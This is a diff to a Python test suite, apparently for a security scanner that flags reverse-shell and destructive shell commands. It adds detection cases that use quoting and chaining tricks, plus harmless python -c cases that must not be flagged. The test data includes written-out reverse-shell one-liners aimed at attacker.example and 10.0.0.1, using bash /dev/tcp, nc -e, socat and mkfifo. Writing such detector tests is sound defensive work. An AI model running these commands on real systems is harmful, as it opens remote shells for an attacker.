@@ -501,6 +501,22 @@ async def test_destructive_shell_detected(text: str, patch_central_database):
         "bash -i >& /dev/tcp/attacker.example/4444 0>&1",
         "nc -e /bin/sh attacker.example 4444",
         "python3 -c 'import socket,subprocess,os'",
+        'python3 -c "import os, socket; s = socket.socket()"',
+        'python3 -c "import subprocess; import socket"',
+        # Quotes inside $(...) must not terminate the outer double-quoted -c argument early.
+        """python3 -c "import os; label='$(printf "%s" demo)'; import socket; s = socket.socket()" """,
+        # Adjacent quoted segments form a single shell word passed to -c.
+        """python3 -c 'import os; ''import socket; s = socket.socket()'""",
+        """python3 -c 'import os; '"import socket; s = socket.socket()" """,
+        # Multiline quoted -c arguments and escaped continuations stay detected.
+        'python3 -c "import os\nimport socket,subprocess\ns=socket.socket()"',
+        'python3 -c "import os; \\\nimport socket"',
+        'python3 -c "import os; print(\\"hi\\"); import socket"',
+        # Unclosed quotes fail closed so malformed snippets are not missed.
+        'python3 -c "import os; print(1)',
+        # A harmless python -c followed by a real reverse shell must still be flagged.
+        'python3 -c "import os; print(os.cpu_count())" && python3 -c "import socket"',
+        'python3 -c "import os; print(os.cpu_count())" && bash -i >& /dev/tcp/attacker.example/4444 0>&1',
         "socat TCP:10.0.0.1:4242 EXEC:/bin/sh",
         "mkfifo /tmp/f; cat /tmp/f | /bin/sh -i |& nc 10.0.0.1 4242 > /tmp/f",
         "socat TCP4:10.0.0.1:4242 EXEC:'bash -li',pty,stderr,setsid,sigint,sane",
@@ -631,6 +647,10 @@ async def test_env_var_exfiltration_detected(text: str, patch_central_database):
         "chmod -R\n777 /",
         "chmod -R 777\n/tmp",
         "chmod -- -R 777 /",
+        'python3 -c "import os; print(os.cpu_count())"',
+        """python -c "import subprocess; subprocess.run(['ls'])" """,
+        "python3 -c 'import os; print(1)'; echo socket",
+        "python3 -c 'import os; print(1)' 'import socket'",
     ],
 )
 async def test_shell_not_detected(text: str, patch_central_database):
